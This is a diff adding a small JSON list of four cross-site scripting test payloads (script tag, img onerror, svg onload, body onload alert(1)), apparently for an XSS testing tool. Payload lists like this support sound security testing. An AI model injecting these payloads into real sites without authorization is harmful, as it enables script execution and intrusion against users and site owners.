@@ -1,0 +1,22 @@
+[
+  {
+    "name": "Basic Alert",
+    "category": "basic",
+    "payload": "<script>alert(1)</script>"
+  },
+  {
+    "name": "IMG XSS",
+    "category": "img",
+    "payload": "<img src=x onerror=alert(1)>"
+  },
+  {
+    "name": "SVG XSS",
+    "category": "svg",
+    "payload": "<svg/onload=alert(1)>"
+  },
+  {
+    "name": "Body Onload",
+    "category": "event",
+    "payload": "<body onload=alert(1)>"
+  }
+]
